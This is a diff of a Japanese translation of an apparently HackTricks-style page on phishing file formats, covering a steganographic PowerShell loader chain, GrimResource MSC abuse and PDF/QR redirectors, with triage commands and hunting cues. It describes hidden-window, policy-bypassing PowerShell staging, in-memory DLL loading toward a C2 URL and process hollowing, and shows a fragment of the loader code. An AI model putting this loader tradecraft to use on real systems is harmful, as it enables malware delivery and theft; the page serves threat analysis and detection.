-最近のローダーチェーンでは、難読化されたJavaScript/VBSが配信され、それがBase64のPowerShell stagerをデコードして実行します。このstagerは画像（多くの場合GIF）をダウンロードします。画像には、固有の開始/終了マーカー間にプレーンテキストとして隠された、Base64エンコード済みの.NET DLLが含まれています。スクリプトはこれらの区切り文字（実際に確認された例: «<<sudo_png>> … <<sudo_odt>>>»）を検索し、間のテキストを抽出してBase64デコードし、バイト列に変換します。その後、アセンブリをメモリ内に読み込み、C2 URLを指定して既知のエントリーメソッドを呼び出します。<sup>[[5]](#references)</sup>
+最近のローダーチェーンでは、難読化されたJavaScript/VBSが配信され、Base64のPowerShellステージャーをデコードして実行します。このステージャーは画像（多くの場合GIF）をダウンロードします。画像には、固有の開始・終了マーカーの間にプレーンテキストとして隠された、Base64エンコード済みの.NET DLLが含まれています。スクリプトはこれらの区切り文字（実際に確認された例: «<<sudo_png>> … <<sudo_odt>>>»）を検索し、その間のテキストを抽出してバイト列にBase64デコードし、アセンブリをメモリ内に読み込んで、既知のエントリメソッドをC2 URLとともに呼び出します。<sup>[[5]](#references)</sup>
 
 ワークフロー
-- ステージ1: アーカイブされたJS/VBSドロッパー → 埋め込みBase64をデコード → `-nop -w hidden -ep bypass` を指定してPowerShell stagerを起動。
-- ステージ2: PowerShell stager → 画像をダウンロードし、マーカーで区切られたBase64を切り出して、.NET DLLをメモリ内に読み込み、C2 URLとオプションを渡してそのメソッド（例: VAI）を呼び出す。
-- ステージ3: ローダーが最終ペイロードを取得し、通常はプロセスホロウイングを介して、信頼されたバイナリ（一般的にはMSBuild.exe）にインジェクトする。<sup>[[7]](#references)[[8]](#references)</sup> プロセスホロウイングと信頼されたユーティリティを介したプロキシ実行について詳しくは、こちらを参照してください:
+- ステージ1: アーカイブ内のJS/VBSドロッパー → 埋め込まれたBase64をデコード → -nop -w hidden -ep bypassを指定してPowerShellステージャーを起動。
+- ステージ2: PowerShellステージャー → 画像をダウンロードし、マーカーで区切られたBase64を切り出して、.NET DLLをメモリ内に読み込み、そのメソッド（例: VAI）をC2 URLとオプションを渡して呼び出す。
+- ステージ3: ローダーが最終ペイロードを取得し、通常はプロセスホロウイングを使って信頼されたバイナリ（一般的にはMSBuild.exe）に注入します。<sup>[[7]](#references)[[8]](#references)</sup>プロセスホロウイングと、信頼されたユーティリティを介したプロキシ実行について詳しくはこちら:
 
 {{#ref}}
 ../../reversing/common-api-used-in-malware.md
 {{#endref}}
 
-画像からDLLを切り出し、.NETメソッドをメモリ内で呼び出すPowerShellの例:
+画像からDLLを切り出し、メモリ内で.NETメソッドを呼び出すPowerShellの例:
 
 <details>
-<summary>PowerShellのステガノグラフィペイロード抽出・ローダー</summary>
+<summary>PowerShellによるステガノグラフィーペイロードの抽出と読み込み</summary>
 
 ```powershell
 # Download the carrier image and extract a Base64 DLL between custom markers, then load and invoke it in-memory
@@ -351,36 +351,36 @@ $null = $method.Invoke($null, @($C2, $env:PROCESSOR_ARCHITECTURE))
 
 </details>
 
-注記
-- これは ATT&CK T1027.003（steganography/marker-hiding）です。<sup>[[6]](#references)</sup> マーカーはキャンペーンごとに異なります。
-- AMSI/ETW bypass と文字列の難読化解除は、assembly の読み込み前に一般的に適用されます。
-- Hunting: ダウンロードした画像を既知の区切り文字でスキャンし、PowerShell が画像にアクセスして直ちに Base64 blob をデコードしている動作を特定します。
+説明
+- これはATT&CK T1027.003（ステガノグラフィー/マーカー隠蔽）に該当します。<sup>[[6]](#references)</sup>マーカーはキャンペーンごとに異なります。
+- アセンブリを読み込む前に、AMSI/ETWのバイパスと文字列の難読化解除が一般的に行われます。
+- ハンティング: ダウンロードされた画像を既知の区切り文字でスキャンし、画像にアクセスして直後にBase64の塊をデコードするPowerShellを特定します。
 
-stego tools と carving techniques も参照してください。
+ステガノグラフィーツールと切り出し技法も参照:
 
 {{#ref}}
 ../../stego/workflow/README.md#quick-triage-checklist-first-10-minutes
 {{#endref}}
 
-## JS/VBS droppers → Base64 PowerShell による staging
+## <span class="translation-source-anchor" id="jsvbs-droppers--base64-powershell-staging"></span>JS/VBSドロッパー → Base64によるPowerShellステージング
 
-繰り返し見られる初期段階では、小さく高度に難読化された `.js` または `.vbs` ファイルがアーカイブ内に配信されます。その唯一の目的は、埋め込まれた Base64 文字列をデコードし、`-nop -w hidden -ep bypass` を指定して PowerShell を起動し、HTTPS 経由で次の stage を開始することです。<sup>[[5]](#references)</sup>
+繰り返し見られる初期ステージは、アーカイブに含まれて配信される小さく高度に難読化された`.js`または`.vbs`ファイルです。その唯一の目的は、埋め込まれたBase64文字列をデコードし、`-nop -w hidden -ep bypass`を指定してPowerShellを起動し、HTTPS経由で次のステージを開始することです。<sup>[[5]](#references)</sup>
 
-骨格となるロジック（抽象化）:
-- 自身のファイルの内容を読み込む
-- ジャンク文字列の間にある Base64 blob を見つける
-- ASCII の PowerShell にデコードする
-- `wscript.exe`/`cscript.exe` から `powershell.exe` を呼び出して実行する
+基本的な処理の流れ（概要）:
+- 自身のファイル内容を読み取る
+- ゴミ文字列の間にあるBase64の塊を特定する
+- ASCII形式のPowerShellにデコードする
+- `wscript.exe`/`cscript.exe`から`powershell.exe`を呼び出して実行する
 
-Hunting の手がかり
-- アーカイブ内の JS/VBS 添付ファイルが、コマンドラインに `-enc`/`FromBase64String` を含む `powershell.exe` を起動する。
-- ユーザーの temp path から `wscript.exe` が `powershell.exe -nop -w hidden` を起動する。
+ハンティングの手がかり
+- アーカイブ内のJS/VBS添付ファイルが、コマンドラインに`-enc`/`FromBase64String`を含む`powershell.exe`を起動する。
+- ユーザーの一時パスから`wscript.exe`が`powershell.exe -nop -w hidden`を起動する。
 
-## 実行コンテナとしての MSC documents (GrimResource)
+## <span class="translation-source-anchor" id="msc-documents-as-execution-containers-grimresource"></span>実行コンテナとしてのMSCドキュメント（GrimResource）
 
-Microsoft Management Console ファイル（`.msc`）は、通常 `mmc.exe` で開かれる XML console 定義です。**GrimResource** は、古い XSS primitive を含む `apds.dll` resource への `StringTable` 参照を悪用するため、細工された console をユーザーが開くと、`mmc.exe` 内で JavaScript が実行されます。確認されたサンプルでは、`transformNode` ベースの難読化と **DotNetToJScript** を組み合わせ、通常の Office macro 経由の手順を使わずに .NET payload をインスタンス化していました。<sup>[[9]](#references)</sup>
+Microsoft Management Consoleファイル（`.msc`）は、通常`mmc.exe`で開くXMLコンソール定義です。**GrimResource**は、古いXSSプリミティブを含む`apds.dll`リソースへの`StringTable`参照を悪用します。そのため、ユーザーが細工されたコンソールを開くと、JavaScriptが`mmc.exe`内で実行されます。観測されたサンプルでは、`transformNode`ベースの難読化と**DotNetToJScript**を組み合わせ、通常のOfficeマクロ経路を使わずに.NETペイロードをインスタンス化していました。<sup>[[9]](#references)</sup>
 
-静的 triage では、信頼できない MSC をテキストとして扱い、**ダブルクリックしないでください**:<sup>[[9]](#references)</sup>
+静的トリアージでは、信頼できないMSCをテキストとして扱い、**絶対に**ダブルクリックしないでください。<sup>[[9]](#references)</sup>
 
 ```bash
 file lure.msc
@@ -389,13 +389,13 @@ grep -Eina 'apds\.dll|res://|StringTable|transformNode|ActiveXObject|FromBase64S
 strings -el lure.msc | grep -Ei 'powershell|cmd\.exe|http|base64'
 ```
 
-High-signal runtime pivotの兆候は、`mmc.exe`によるCLRまたはscriptコンポーネントの読み込み、ネットワーク接続の作成、`powershell.exe`、`cmd.exe`、`wscript.exe`、`cscript.exe`、`mshta.exe`、`rundll32.exe`、または予期しない実行ファイルの起動です。この形式自体は正規のものなので、すべてのMSCをブロックするのではなく、**起点 + 不審なXML/scriptコンテンツ + `mmc.exe`の挙動**を相関させて検知する必要があります。<sup>[[9]](#references)</sup>
+高いシグナル性を持つ実行時の着目点は、`mmc.exe`によるCLRまたはスクリプトコンポーネントの読み込み、ネットワーク接続の確立、`powershell.exe`、`cmd.exe`、`wscript.exe`、`cscript.exe`、`mshta.exe`、`rundll32.exe`、または予期しない実行ファイルの起動です。この形式自体は正規のものなので、すべてのMSCをブロックするのではなく、**送信元 + 不審なXML/スクリプト内容 + `mmc.exe`の挙動**を相関させて検知する必要があります。<sup>[[9]](#references)</sup>
 
-## PDF/QRリダイレクターとpayloadの出し分け
+## <span class="translation-source-anchor" id="pdfqr-redirectors-and-payload-gating"></span>PDF/QRリダイレクターとペイロード配信の条件分岐
 
-PDFは、悪用可能な脆弱性がなくても有用です。最近のキャンペーンでは、無害そうな文書に**QRコードまたは通常のリンク**を配置し、ブラウザーのセッションをメールの制御外へ移し、宛先を受信者のアドレスに合わせて個別化しています。Microsoftは2025年、QRコードのURLが受信者ごとに異なり、RaccoonO365の認証情報を窃取するインフラストラクチャに誘導するPDFを報告しました。これと並行する一連の手口では、IP/環境による判定を使い、選別された訪問者にはJavaScript/MSIへのパスを返す一方、スキャナーや許可されていないクライアントには無害なPDFを返していました。<sup>[[10]](#references)</sup>
+PDFは、悪用可能な脆弱性がなくても攻撃に利用できます。最近のキャンペーンでは、無害に見える文書に**QRコードまたは一般的なリンク**を配置し、ブラウザーのセッションをメールの保護機能の外へ誘導して、宛先を受信者のメールアドレスに合わせて個別化します。Microsoftは、QRコードのURLが受信者ごとに異なり、RaccoonO365の認証情報窃取インフラにつながる2025年のPDFを報告しました。並行する別の攻撃チェーンでは、IPアドレスや環境に応じた判定により、選別された訪問者にはJavaScript/MSIへの経路を返す一方、スキャナーや許可されていないクライアントには無害なPDFを返していました。<sup>[[10]](#references)</sup>
 
-PDFのアクションと、レンダリングしたQRコードの両方をトリアージしてください。QRコードは抽出可能な画像として保存されず、ベクター描画されている場合があるため、埋め込み画像を抽出するだけでなく、すべてのページをラスタライズしてください。
+PDF内の操作と、レンダリングしたQRコードの両方をトリアージしてください。QRコードは抽出可能な画像として保存されず、ベクター描画されている場合があるため、埋め込み画像の抽出に加えて、すべてのページをラスタライズしてください。
 
 ```bash
 pdfid.py lure.pdf
@@ -407,11 +407,11 @@ pdftoppm -png -r 300 lure.pdf page
 zbarimg --quiet image-*.png page-*.png
 ```
 
-隔離された分析システムから、認証せずにデコード後の宛先とリダイレクトを調べます。有用な探索の手掛かりには、本文がほぼ空のQRコードのみのPDF、クエリパラメーターに埋め込まれた受信者のメールアドレス、信頼できるホスティングサービスを経由する複数のリダイレクト、IP、位置情報、cookie、referrer、user agentに応じて返される異なるコンテンツなどがあります。単一のsandbox fetchではおとりしか返されない場合があるため、制御したプロファイルでリクエストを比較します。<sup>[[10]](#references)</sup>
+隔離された分析システムから、認証せずにデコードした遷移先とリダイレクトを調査してください。有用なハンティングの特徴には、メール本文がほぼ空でQRコードのみを含むPDF、クエリパラメーターに埋め込まれた受信者のメールアドレス、信頼性の高いホスティングサービスを経由する複数のリダイレクト、IPアドレス、地理的位置、Cookie、リファラー、ユーザーエージェントに応じて異なるコンテンツが返されることなどがあります。単一のサンドボックスによる取得ではおとりしか受信できない場合があるため、制御されたプロファイルを使ってリクエストを比較してください。<sup>[[10]](#references)</sup>
 
-## NTLM hashesを盗むためのWindowsファイル
+## <span class="translation-source-anchor" id="windows-files-to-steal-ntlm-hashes"></span>NTLMハッシュを窃取するWindowsファイル
 
-**NTLM credsを盗める場所**のページを確認してください。
+**NTLM認証情報を窃取する場所**についてのページをご確認ください。
 
 {{#ref}}
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
@@ -422,20 +422,20 @@ zbarimg --quiet image-*.png page-*.png
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [HTB Job – LibreOffice macro → IIS webshell → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
-- [2] [Check Point Research – ZipLineキャンペーン：米国企業を標的とした高度なPhishing攻撃](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
-- [3] [Rapid7 – Malware à la Mode：中国をテーマにしたloaderチェーンを通じてDropping Elephantのtradecraftを追跡](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
-- [4] [TypeLibを乗っ取る – 新しいCOM persistence手法（CICADA8）](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
-- [5] [Unit 42 – PhantomVAI Loaderがさまざまなinfostealerを配信](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
-- [6] [MITRE ATT&CK – Steganography（T1027.003）](https://attack.mitre.org/techniques/T1027/003/)
-- [7] [MITRE ATT&CK – Process Hollowing（T1055.012）](https://attack.mitre.org/techniques/T1055/012/)
-- [8] [MITRE ATT&CK – 信頼された開発者ユーティリティのProxy Execution：MSBuild（T1127.001）](https://attack.mitre.org/techniques/T1127/001/)
+- [1] [HTB Job – LibreOfficeマクロ → IIS Webシェル → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
+- [2] [Check Point Research – ZipLineキャンペーン：米国企業を標的とした巧妙なフィッシング攻撃](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
+- [3] [Rapid7 – Malware à la Mode：Chinaをテーマにしたローダーチェーンを通じてDropping Elephantの手口を追跡](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
+- [4] [TypeLibの乗っ取り – 新たなCOM永続化手法（CICADA8）](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
+- [5] [Unit 42 – PhantomVAIローダー、多種多様な情報窃取マルウェアを配信](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
+- [6] [MITRE ATT&CK – ステガノグラフィ（T1027.003）](https://attack.mitre.org/techniques/T1027/003/)
+- [7] [MITRE ATT&CK – プロセスのハロウイング（T1055.012）](https://attack.mitre.org/techniques/T1055/012/)
+- [8] [MITRE ATT&CK – 信頼された開発者ユーティリティのプロキシ実行：MSBuild（T1127.001）](https://attack.mitre.org/techniques/T1127/001/)
 - [9] [Elastic Security Labs – GrimResource：初期アクセスと回避にMicrosoft Management Consoleを利用](https://www.elastic.co/security-labs/threat-command/grimresource)
-- [10] [Microsoft Security Blog – 脅威アクター、税務シーズンに便乗して税金をテーマにしたPhishingキャンペーンを展開](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
-- [11] [Cisco Talos – UAT-11587の配信チェーンとAntino backdoor](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
-- [12] [FortiGuard Labs - BITTERがPapRATで武器を拡充](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
+- [10] [Microsoft Security Blog – 脅威アクターが納税シーズンに便乗し、税金をテーマにしたフィッシングキャンペーンを展開](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
+- [11] [Cisco Talos – UAT-11587の配信チェーンとAntinoバックドア](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
+- [12] [FortiGuard Labs - BITTERがPapRATで武器庫を拡充](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
 - [13] [Microsoft Learn - ftpコマンド](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ftp)
 - [14] [LOLBAS - Ftp.exe](https://lolbas-project.github.io/lolbas/Binaries/Ftp/)
-- [15] [Microsoft Learn - Custom Action Type 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
-- [16] [Microsoft Learn - Custom Action Return Processing Options](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
+- [15] [Microsoft Learn - カスタムアクションタイプ2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
+- [16] [Microsoft Learn - カスタムアクションの戻り値処理オプション](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
 {{#include ../../banners/hacktricks-training.md}}
